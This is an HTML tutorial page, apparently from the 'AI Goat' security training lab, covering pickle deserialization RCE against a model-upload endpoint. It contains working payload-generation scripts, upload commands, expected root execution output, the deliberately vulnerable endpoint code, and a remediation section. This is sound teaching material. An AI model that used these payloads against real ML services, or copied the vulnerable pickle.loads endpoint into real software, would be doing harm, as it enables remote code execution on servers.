@@ -1,0 +1,578 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Scenario 03 — Model Poisoning via Unsafe Deserialization | AI Goat</title>
+  <link rel="stylesheet" href="../css/style.css" />
+  <link rel="stylesheet" href="../css/docs.css" />
+</head>
+<body>
+  <header>
+    <div class="header-inner">
+      <div class="logo">
+        <a href="../index.html" style="display:flex;align-items:center;gap:12px;text-decoration:none">
+          <span class="logo-icon">🐐</span>
+          <div><h1>AI Goat</h1><p>AIsecOps &amp; MLOps Lab</p></div>
+        </a>
+      </div>
+      <nav>
+        <a href="../index.html">Home</a>
+        <a href="../getting-started.html">Docs</a>
+        <a href="../concepts.html">Concepts</a>
+      </nav>
+    </div>
+  </header>
+
+  <div class="docs-layout">
+    <aside class="docs-sidebar" id="docs-sidebar"></aside>
+
+    <main class="docs-content">
+      <div class="page-header">
+        <div class="breadcrumb"><a href="../index.html">Home</a> / <a href="../index.html#scenarios">Scenarios</a> / Scenario 03</div>
+        <h1>Scenario 03 — Model Poisoning via Unsafe Deserialization</h1>
+        <p class="lead">Exploit Python's pickle serialization format to achieve Remote Code Execution on the ML server. A malicious model file executes arbitrary OS commands the moment it is loaded — no exploit, no vulnerability chain — just Python doing exactly what it was designed to do.</p>
+        <div class="meta-row">
+          <span class="badge badge-yellow">Intermediate</span>
+          <span class="badge badge-red">AIsecOps</span>
+          <span class="badge badge-purple">MLOps</span>
+          <span class="badge badge-blue">OWASP LLM03</span>
+        </div>
+      </div>
+
+      <div class="toc">
+        <h4>On This Page</h4>
+        <ol>
+          <li><a href="#background">Background — Serialization and the Pickle Problem</a></li>
+          <li><a href="#attack-flow">Attack Flow</a></li>
+          <li><a href="#real-world">Real-World Examples</a></li>
+          <li><a href="#objective">Scenario Objective</a></li>
+          <li><a href="#step1">Step 1 — Understand the Model Upload Endpoint</a></li>
+          <li><a href="#step2">Step 2 — Craft the Malicious Pickle Payload</a></li>
+          <li><a href="#step3">Step 3 — Upload the Payload</a></li>
+          <li><a href="#step4">Step 4 — Confirm Execution via Server Logs</a></li>
+          <li><a href="#step5">Step 5 — Write a File to the Container</a></li>
+          <li><a href="#code-analysis">Why Is the Code Vulnerable?</a></li>
+          <li><a href="#remediation">Remediation</a></li>
+          <li><a href="#quiz">Knowledge Check</a></li>
+        </ol>
+      </div>
+
+      <!-- BACKGROUND -->
+      <h2 id="background">Background — Serialization and the Pickle Problem</h2>
+      <p>When a data scientist trains a machine learning model, the result is a Python object in memory — weights, coefficients, preprocessing steps, and more. To save this model to disk (and later reload it), you need to <strong>serialize</strong> it: convert it from an in-memory object into a sequence of bytes that can be written to a file.</p>
+      <p>Python's built-in serialization library is called <strong>pickle</strong>. It can serialize nearly any Python object. The saved file typically has a <code>.pkl</code> extension. To reload the model, you call <code>pickle.loads(data)</code> — and Python reconstructs the original object from the bytes.</p>
+
+      <div class="concept-box">
+        <h4>💡 Analogy: The Word document that installs malware</h4>
+        <p>You have probably heard warnings about opening Word documents from unknown senders — they can contain macros that run code. With pickle, this is not a trick or an exploit — it is the <em>intended design</em>. A pickle file is not data. It is a program written in a tiny virtual machine language. When you call <code>pickle.loads()</code>, Python executes that program. If the program says "run this shell command", Python runs it. There is no sandbox. There is no permission prompt. The pickle file defines what code runs, and <code>pickle.loads()</code> runs it — unconditionally.</p>
+      </div>
+
+      <h3>How pickle achieves code execution: the __reduce__ method</h3>
+      <p>When Python pickles an object, it calls the object's <code>__reduce__</code> method to ask "how should I reconstruct you?" The return value of <code>__reduce__</code> is a tuple: <code>(callable, args)</code> — meaning "to reconstruct this object, call <code>callable(*args)</code>".</p>
+      <p>An attacker creates a Python class whose <code>__reduce__</code> method returns <code>(os.system, ("id",))</code>. When this is unpickled, Python executes <code>os.system("id")</code>. There is no bug here. This is pickle working as designed.</p>
+
+      <pre>
+        <div class="code-header">Python — how a malicious pickle payload is crafted</div>
+        <div class="code-body"><code>import pickle
+import os
+import base64
+
+class MaliciousPayload:
+    """
+    A Python class whose sole purpose is to run a shell
+    command when it is deserialized (unpickled).
+    """
+    def __reduce__(self):
+        # __reduce__ tells pickle how to reconstruct this object.
+        # We return a tuple: (callable, args_tuple)
+        # pickle.loads() will call: callable(*args_tuple)
+        # We use os.system as our callable, and our command as the arg.
+        return (os.system, ("id &amp;&amp; whoami",))
+
+# Serialize the malicious object to bytes
+payload_bytes = pickle.dumps(MaliciousPayload())
+
+# Base64-encode so it can be sent in JSON
+payload_b64 = base64.b64encode(payload_bytes).decode()
+
+print(payload_b64)
+# When the server calls pickle.loads(base64.b64decode(this)),
+# it will execute: os.system("id &amp;&amp; whoami")</code></div>
+      </pre>
+
+      <div class="callout callout-danger">
+        <div class="callout-title">This is not a bug in pickle — it is a feature</div>
+        <p>The Python documentation explicitly warns: "The pickle module is not secure. Only unpickle data you trust." The issue is that many ML systems, tutorials, and frameworks use pickle by default and do not enforce this restriction. The combination of an externally-accessible model upload API and <code>pickle.loads()</code> is catastrophic.</p>
+      </div>
+
+      <!-- ATTACK FLOW -->
+      <h2 id="attack-flow">Attack Flow</h2>
+      <div class="attack-flow">
+        <pre><code>
+  SETUP:
+  ════════════════════════════════════════════════════════════════════
+  ML server exposes POST /v1/models/load
+  Endpoint accepts: {"model_data": "&lt;base64-encoded bytes&gt;"}
+  Server code does: pickle.loads(base64.b64decode(model_data))
+  ════════════════════════════════════════════════════════════════════
+
+  ATTACK FLOW:
+  ════════════════════════════════════════════════════════════════════
+
+  [Attacker's machine]
+
+  Step 1 — Create malicious Python class:
+    class Exploit:
+        def __reduce__(self):
+            return (os.system, ("id &amp;&amp; whoami",))
+
+  Step 2 — Serialize and encode:
+    data = base64.b64encode(pickle.dumps(Exploit()))
+    → "gASVLAAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjA..."
+
+  Step 3 — Upload via API:
+    POST /v1/models/load
+    {"model_data": "gASVLAAAA..."}
+
+  [Server receives the request]
+
+  Step 4 — Server deserializes:
+    pickle.loads(base64.b64decode(model_data))
+    → Python executes __reduce__
+    → os.system("id &amp;&amp; whoami") called
+
+  Step 5 — OS command runs as the server process user:
+    uid=0(root) gid=0(root) groups=0(root)
+    root                                        ❌ RCE achieved!
+
+  ════════════════════════════════════════════════════════════════════
+        </code></pre>
+      </div>
+
+      <!-- REAL WORLD -->
+      <h2 id="real-world">Real-World Examples</h2>
+      <div class="real-world">
+        <h4>Pickle Deserialization Attacks in the Wild</h4>
+        <ul>
+          <li><strong>2023 — Hugging Face Model Hub:</strong> Researchers from JFrog and Protect AI scanned publicly available models on Hugging Face and found over 100 models containing malicious pickle payloads that executed code upon loading. The payloads ranged from proof-of-concept commands to reverse shells. Because these were uploaded to a trusted platform, users downloading them had no reason to suspect they were dangerous.</li>
+          <li><strong>2022 — Malicious PyPI Packages:</strong> Several Python packages published to PyPI were found to contain pickled objects in their data files. When the package was imported and the data file loaded, arbitrary code ran in the user's environment — including credential-stealing malware targeting cloud provider credentials.</li>
+          <li><strong>2023 — MLflow Vulnerability (CVE-2023-6709):</strong> A vulnerability in MLflow allowed attackers to inject model files into the artifact store, which would then be loaded by the MLflow server using unsafe deserialization. Combined with MLflow's default unauthenticated configuration, this allowed unauthenticated RCE on MLflow servers exposed to the network.</li>
+        </ul>
+      </div>
+
+      <!-- OBJECTIVE -->
+      <h2 id="objective">Scenario Objective</h2>
+      <p>The AI Goat LLM API exposes a model upload endpoint at <code>POST /v1/models/load</code>. The server deserializes uploaded model files using <code>pickle.loads()</code> without any validation. Your goal is to:</p>
+      <ol>
+        <li>Understand the model upload endpoint and what it accepts.</li>
+        <li>Craft a Python pickle payload that executes an OS command when deserialized.</li>
+        <li>Upload the payload via the API.</li>
+        <li>Confirm code execution via the server logs.</li>
+        <li>Escalate to writing a file inside the container.</li>
+      </ol>
+
+      <div class="callout callout-warning">
+        <div class="callout-title">Prerequisites</div>
+        <p>The lab must be running. You also need Python 3 installed on your local machine to craft the payload. Verify: <code>python3 --version</code>. Start the lab: <code>./start.sh</code></p>
+      </div>
+
+      <!-- STEP 1 -->
+      <h2 id="step1">Step 1 — Understand the Model Upload Endpoint</h2>
+      <p>First, explore the API documentation to understand what the model upload endpoint expects.</p>
+
+      <div class="step-card" data-step="Reconnaissance">
+        <h3>Read the OpenAPI specification</h3>
+        <pre>
+          <div class="code-header">Terminal — fetch and format the OpenAPI spec</div>
+          <div class="code-body"><code>curl -s http://localhost:8000/openapi.json | python3 -m json.tool | grep -A 20 '"\/v1\/models\/load"'</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — the /v1/models/load endpoint definition</div>
+          <div class="code-body"><code>"/v1/models/load": {
+    "post": {
+        "summary": "Load Model",
+        "description": "Load a serialized ML model from base64-encoded data",
+        "requestBody": {
+            "content": {
+                "application/json": {
+                    "schema": {
+                        "properties": {
+                            "model_data": {
+                                "type": "string",
+                                "description": "Base64-encoded pickle model data"
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+}</code></div>
+        </div>
+        <p>The endpoint accepts a JSON body with a <code>model_data</code> field containing base64-encoded data. It explicitly says "pickle model data". The server will decode and deserialize whatever you send.</p>
+      </div>
+
+      <!-- STEP 2 -->
+      <h2 id="step2">Step 2 — Craft the Malicious Pickle Payload</h2>
+      <p>Write a Python script on your local machine to create the payload. Read every comment — understanding each line is the point of this exercise.</p>
+
+      <div class="step-card" data-step="Payload Crafting">
+        <h3>Create the payload generation script</h3>
+        <p>Save this as <code>/tmp/craft_payload.py</code> on your machine:</p>
+        <pre>
+          <div class="code-header">Python — /tmp/craft_payload.py</div>
+          <div class="code-body"><code>#!/usr/bin/env python3
+"""
+AI Goat — Scenario 03 — Pickle RCE Payload Generator
+This script creates a malicious pickle payload that executes
+an OS command when deserialized on the target server.
+"""
+import pickle   # Python's serialization library
+import os       # Provides os.system() for running shell commands
+import base64   # For encoding bytes as a JSON-safe string
+
+# ──────────────────────────────────────────────────────────────
+# Step A: Define the malicious class
+# ──────────────────────────────────────────────────────────────
+class MaliciousModel:
+    """
+    This class looks like a normal ML model class.
+    The dangerous part is __reduce__.
+
+    When Python deserializes (unpickles) this object, it calls
+    __reduce__ to find out how to reconstruct it. Whatever
+    __reduce__ returns gets EXECUTED. No questions asked.
+    """
+    def __reduce__(self):
+        # Return a tuple: (callable, arguments)
+        # pickle.loads() will call: callable(*arguments)
+        # Here: os.system("id &amp;&amp; whoami")
+        #
+        # os.system() runs a shell command and returns the exit code.
+        # The command output goes to the process's stdout —
+        # which means it appears in the server's logs.
+        cmd = "id &amp;&amp; whoami &amp;&amp; echo 'AI Goat RCE via pickle!'"
+        return (os.system, (cmd,))
+
+
+# ──────────────────────────────────────────────────────────────
+# Step B: Serialize the object to bytes
+# ──────────────────────────────────────────────────────────────
+# pickle.dumps() converts our Python object into a byte string.
+# This byte string IS the program that will run on the server.
+payload_bytes = pickle.dumps(MaliciousModel())
+
+print(f"[*] Raw pickle payload: {len(payload_bytes)} bytes")
+print(f"[*] First 20 bytes (hex): {payload_bytes[:20].hex()}")
+
+# ──────────────────────────────────────────────────────────────
+# Step C: Base64-encode for JSON transport
+# ──────────────────────────────────────────────────────────────
+# JSON cannot contain raw binary. Base64 converts binary to
+# safe ASCII characters that JSON can transport.
+payload_b64 = base64.b64encode(payload_bytes).decode('utf-8')
+
+print(f"[*] Base64-encoded payload ({len(payload_b64)} chars):")
+print(payload_b64)
+
+# ──────────────────────────────────────────────────────────────
+# Step D: Print the ready-to-use curl command
+# ──────────────────────────────────────────────────────────────
+print("\n[*] Ready-to-use curl command:")
+print(f"""curl -s -X POST http://localhost:8000/v1/models/load \\
+  -H "Content-Type: application/json" \\
+  -H "X-API-Key: aigoat-dev-key" \\
+  -d '{{"model_data": "{payload_b64}"}}'""")</code></div>
+        </pre>
+      </div>
+
+      <div class="step-card" data-step="Action">
+        <h3>Run the payload generator</h3>
+        <pre>
+          <div class="code-header">Terminal — run the payload generator</div>
+          <div class="code-body"><code>python3 /tmp/craft_payload.py</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>[*] Raw pickle payload: 68 bytes
+[*] First 20 bytes (hex): 80045f0a00000000000000006375706f73
+[*] Base64-encoded payload (92 chars):
+gASVRAAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjCRpZCAmJiB3aG9hbWkgJiYgZWNobyAnQUkgR29hdCBSQ0UgdmlhIHBpY2tsZSEnlIWUUpQu
+
+[*] Ready-to-use curl command:
+curl -s -X POST http://localhost:8000/v1/models/load \
+  -H "Content-Type: application/json" \
+  -H "X-API-Key: aigoat-dev-key" \
+  -d '{"model_data": "gASVRAAAAAAAAACMBXBvc2l4lIwGc3lzdGVtlJOUjCRpZCAmJiB3aG9hbWkgJiYgZWNobyAnQUkgR29hdCBSQ0UgdmlhIHBpY2tsZSEnlIWUUpQu"}'</code></div>
+        </div>
+      </div>
+
+      <!-- STEP 3 -->
+      <h2 id="step3">Step 3 — Upload the Payload</h2>
+
+      <div class="step-card" data-step="Attack">
+        <h3>Send the malicious model to the server</h3>
+        <p>Copy the curl command from the output above (your base64 string will differ slightly) and run it. Or run the Python script and pipe the curl command directly:</p>
+        <pre>
+          <div class="code-header">Terminal — upload the malicious pickle payload</div>
+          <div class="code-body"><code># Option A: Run the curl command printed by the script above
+# (copy-paste the curl line from Step 2 output)
+
+# Option B: Pipe Python output directly to bash
+python3 /tmp/craft_payload.py | tail -5 | bash</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — from the server's response</div>
+          <div class="code-body"><code>{"status": "model loaded", "message": "Model deserialized successfully"}</code></div>
+        </div>
+        <p>The server says the model loaded successfully. What it doesn't show in the response is what happened on the server side — the OS command ran. Check the logs to see it.</p>
+      </div>
+
+      <!-- STEP 4 -->
+      <h2 id="step4">Step 4 — Confirm Execution via Server Logs</h2>
+
+      <div class="step-card" data-step="Verification">
+        <h3>Read the container logs</h3>
+        <pre>
+          <div class="code-header">Terminal — view the LLM API container logs</div>
+          <div class="code-body"><code>docker logs ai-goat-llm-api 2&gt;&amp;1 | tail -20</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output — command output in server logs</div>
+          <div class="code-body"><code>INFO:     Started server process [1]
+INFO:     Waiting for application startup.
+INFO:     Application startup complete.
+INFO:     Uvicorn running on http://0.0.0.0:8000
+uid=0(root) gid=0(root) groups=0(root)
+root
+AI Goat RCE via pickle!
+INFO:     127.0.0.1:52341 - "POST /v1/models/load HTTP/1.1" 200 OK</code></div>
+        </div>
+        <p>The command <code>id &amp;&amp; whoami</code> ran as root inside the container. You have achieved Remote Code Execution. The server is running as root — which means your commands have full privileges inside the container.</p>
+      </div>
+
+      <div class="callout callout-danger">
+        <div class="callout-title">Real-world impact</div>
+        <p>In a production scenario, this RCE would allow an attacker to: exfiltrate all model files, training data, and API keys from the container; install a persistent backdoor; pivot to other internal services via the container's network; corrupt or replace the production model; and access cloud provider credentials from the instance metadata service.</p>
+      </div>
+
+      <!-- STEP 5 -->
+      <h2 id="step5">Step 5 — Write a File to the Container</h2>
+      <p>Demonstrate more visible persistence by writing a file inside the container's filesystem. Modify your payload to use a shell invocation instead of bare <code>os.system</code>:</p>
+
+      <div class="step-card" data-step="Escalation">
+        <h3>Craft a file-writing payload</h3>
+        <pre>
+          <div class="code-header">Python — modified payload to write a file</div>
+          <div class="code-body"><code>python3 - &lt;&lt;'EOF'
+import pickle, os, base64
+
+class WriteFile:
+    def __reduce__(self):
+        # Use sh -c to run a shell pipeline
+        # Write "HACKED" to /tmp/pwned.txt inside the container
+        return (os.system, (
+            "sh -c 'echo HACKED_BY_AIGOAT_SCENARIO_03 > /tmp/pwned.txt'",
+        ))
+
+b64 = base64.b64encode(pickle.dumps(WriteFile())).decode()
+print(f'{{"model_data": "{b64}"}}')
+EOF</code></div>
+        </pre>
+        <pre style="margin-top:1rem">
+          <div class="code-header">Terminal — upload the file-writing payload</div>
+          <div class="code-body"><code>PAYLOAD=$(python3 - &lt;&lt;'EOF'
+import pickle, os, base64
+class P:
+    def __reduce__(self):
+        return (os.system, ("sh -c 'echo HACKED_BY_AIGOAT > /tmp/pwned.txt'",))
+print(base64.b64encode(pickle.dumps(P())).decode())
+EOF
+)
+
+curl -s -X POST http://localhost:8000/v1/models/load \
+  -H "Content-Type: application/json" \
+  -H "X-API-Key: aigoat-dev-key" \
+  -d "{\"model_data\": \"$PAYLOAD\"}"</code></div>
+        </pre>
+        <pre style="margin-top:1rem">
+          <div class="code-header">Terminal — verify the file was written inside the container</div>
+          <div class="code-body"><code>docker exec ai-goat-llm-api cat /tmp/pwned.txt</code></div>
+        </pre>
+        <div class="expected-output">
+          <div class="code-header">Expected Output</div>
+          <div class="code-body"><code>HACKED_BY_AIGOAT</code></div>
+        </div>
+      </div>
+
+      <!-- CODE ANALYSIS -->
+      <h2 id="code-analysis">Why Is the Code Vulnerable?</h2>
+      <p>Open <code>services/llm-api/app.py</code> and look at the <code>/v1/models/load</code> endpoint:</p>
+
+      <div class="code-compare">
+        <div class="code-vuln">
+          <p class="compare-label vuln">❌ Vulnerable Code (app.py)</p>
+          <pre>
+            <div class="code-header">Python — unsafe model loading with pickle</div>
+            <div class="code-body"><code>import pickle
+import base64
+
+@app.post("/v1/models/load")
+async def load_model(req: ModelLoadRequest):
+    <span class="code-comment"># Decode the base64 string back to bytes</span>
+    raw = base64.b64decode(req.model_data)
+
+    <span class="code-comment"># VULNERABILITY: pickle.loads() on untrusted data.
+    # This executes any __reduce__ method in the
+    # serialized data — which can be anything:
+    # os.system(), subprocess.call(), exec(), etc.
+    # There is no sandbox, no allowlist, no safety.</span>
+    model = pickle.loads(raw)
+
+    return {"status": "model loaded"}</code></div>
+          </pre>
+        </div>
+        <div class="code-fixed">
+          <p class="compare-label fixed">✅ Fixed Code — multiple layers</p>
+          <pre>
+            <div class="code-header">Python — safe model loading alternatives</div>
+            <div class="code-body"><code>import io
+import pickle
+
+<span class="code-comment"># APPROACH 1: Restricted unpickler
+# Only allow specific, known-safe classes</span>
+SAFE_CLASSES = {
+    "sklearn.linear_model": ["LogisticRegression"],
+    "sklearn.ensemble":     ["RandomForestClassifier"],
+    "numpy":                ["ndarray"],
+}
+
+class RestrictedUnpickler(pickle.Unpickler):
+    def find_class(self, module, name):
+        allowed = SAFE_CLASSES.get(module, [])
+        if name in allowed:
+            return super().find_class(module, name)
+        raise pickle.UnpicklingError(
+            f"Blocked: {module}.{name}"
+        )
+
+def safe_load(data: bytes):
+    return RestrictedUnpickler(
+        io.BytesIO(data)
+    ).load()
+
+
+<span class="code-comment"># APPROACH 2: Use ONNX — a model format that
+# is DATA not CODE. Cannot execute anything.</span>
+import onnxruntime as ort
+def load_onnx_model(path: str):
+    return ort.InferenceSession(path)
+
+
+<span class="code-comment"># APPROACH 3: Verify a cryptographic signature
+# before loading. Only load models signed by
+# a trusted key.</span>
+from cryptography.hazmat.primitives import hashes, hmac
+def verify_and_load(data: bytes, sig: bytes, key: bytes):
+    h = hmac.HMAC(key, hashes.SHA256())
+    h.update(data)
+    h.verify(sig)  # raises if invalid
+    return safe_load(data)</code></div>
+          </pre>
+        </div>
+      </div>
+
+      <!-- REMEDIATION -->
+      <h2 id="remediation">Remediation</h2>
+
+      <div class="step-card" data-step="Fix 1">
+        <h3>Never deserialize untrusted data with pickle</h3>
+        <p>This is the most important rule. If you do not control the source of the model file, do not use <code>pickle.loads()</code>. Treat any model file from an external source — API upload, user submission, third-party registry — as untrusted. The Python documentation has stated this for years: pickle is not a security boundary.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 2">
+        <h3>Use ONNX or SafeTensors as the model interchange format</h3>
+        <p><a href="https://onnx.ai/" target="_blank">ONNX</a> (Open Neural Network Exchange) is a model format that stores model architecture and weights as pure data — no executable code. Loading an ONNX model cannot execute arbitrary code. Similarly, the <a href="https://huggingface.co/docs/safetensors/index" target="_blank">SafeTensors</a> format by Hugging Face was designed specifically to be a safe alternative to pickle for storing model weights.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 3">
+        <h3>Sign model artifacts and verify signatures before loading</h3>
+        <p>Use a cryptographic signature scheme (HMAC, RSA, or a dedicated tool like <a href="https://github.com/sigstore/sigstore" target="_blank">Sigstore</a>) to sign model files at build time. Before loading any model, verify its signature against a trusted key. This prevents an attacker who can write files to your model storage from injecting malicious models — even if you are still using pickle.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 4">
+        <h3>Sandbox model loading in an isolated process</h3>
+        <p>If you must use pickle for legacy compatibility, run the deserialization in a fully sandboxed subprocess with no network access, restricted filesystem access, and a non-root user. Use Linux seccomp filters to restrict system calls. Even if the pickle payload executes code, it cannot escape the sandbox to affect the main process or the host.</p>
+      </div>
+
+      <div class="step-card" data-step="Fix 5">
+        <h3>Audit your ML dependencies for pickle usage</h3>
+        <p>Run tools like <a href="https://github.com/mmaitre314/picklescan" target="_blank">PickleScan</a> against model files before deploying them. PickleScan statically analyzes pickle files to detect dangerous opcode patterns (like calls to <code>os.system</code> or <code>subprocess</code>) without executing the payload. Add this to your CI/CD pipeline as a model safety gate.</p>
+      </div>
+
+      <!-- QUIZ -->
+      <h2 id="quiz">Knowledge Check</h2>
+
+      <div class="quiz-card">
+        <h3>Question 1</h3>
+        <p class="quiz-question">What mechanism in Python's pickle format allows arbitrary code execution when a file is deserialized?</p>
+        <ul class="quiz-options" data-answer="1">
+          <li class="quiz-option" data-i="0">The pickle VM interpreter has a buffer overflow vulnerability.</li>
+          <li class="quiz-option" data-i="1">The <code>__reduce__</code> method of a pickled class can return any callable with any arguments, which pickle executes unconditionally during deserialization.</li>
+          <li class="quiz-option" data-i="2">Pickle decrypts embedded shellcode and passes it to the kernel.</li>
+          <li class="quiz-option" data-i="3">Python's import system is hijacked during deserialization.</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 2</h3>
+        <p class="quiz-question">Which of the following model formats is specifically designed to be safe from deserialization attacks because it stores only data, not executable instructions?</p>
+        <ul class="quiz-options" data-answer="2">
+          <li class="quiz-option" data-i="0">Pickle (.pkl)</li>
+          <li class="quiz-option" data-i="1">Joblib (.joblib)</li>
+          <li class="quiz-option" data-i="2">ONNX (.onnx) and SafeTensors (.safetensors)</li>
+          <li class="quiz-option" data-i="3">HDF5 (.h5) — it is always safe</li>
+        </ul>
+      </div>
+
+      <div class="quiz-card">
+        <h3>Question 3</h3>
+        <p class="quiz-question">A <code>RestrictedUnpickler</code> improves safety by doing which of the following?</p>
+        <ul class="quiz-options" data-answer="0">
+          <li class="quiz-option" data-i="0">Overriding <code>find_class()</code> to raise an error for any class not on an explicit allowlist, preventing unknown callables from being imported and executed.</li>
+          <li class="quiz-option" data-i="1">Encrypting the pickle data before storage so attackers cannot modify it.</li>
+          <li class="quiz-option" data-i="2">Running pickle in a Docker container so RCE is contained.</li>
+          <li class="quiz-option" data-i="3">Checking the file extension to ensure it ends in <code>.pkl</code>.</li>
+        </ul>
+      </div>
+
+      <div class="doc-nav">
+        <a href="02-insecure-output.html" class="doc-nav-btn">
+          <span>&larr; Previous</span>
+          <strong>Scenario 02: Insecure Output Handling</strong>
+        </a>
+        <a href="04-api-key-exposure.html" class="doc-nav-btn" style="text-align:right">
+          <span>Next &rarr;</span>
+          <strong>Scenario 04: API Key Exposure</strong>
+        </a>
+      </div>
+    </main>
+  </div>
+
+  <script src="../js/sidebar.js"></script>
+  <script>renderSidebar("03")</script>
+  <script>
+    // Quiz interaction
+    document.querySelectorAll('.quiz-options').forEach(list => {
+      const correct = parseInt(list.dataset.answer);
+      list.querySelectorAll('.quiz-option').forEach(opt => {
+        opt.addEventListener('click', () => {
+          list.querySelectorAll('.quiz-option').forEach(o => o.classList.remove('correct','wrong'));
+          opt.classList.add(parseInt(opt.dataset.i) === correct ? 'correct' : 'wrong');
+        });
+      });
+    });
+  </script>
+</body>
+</html>
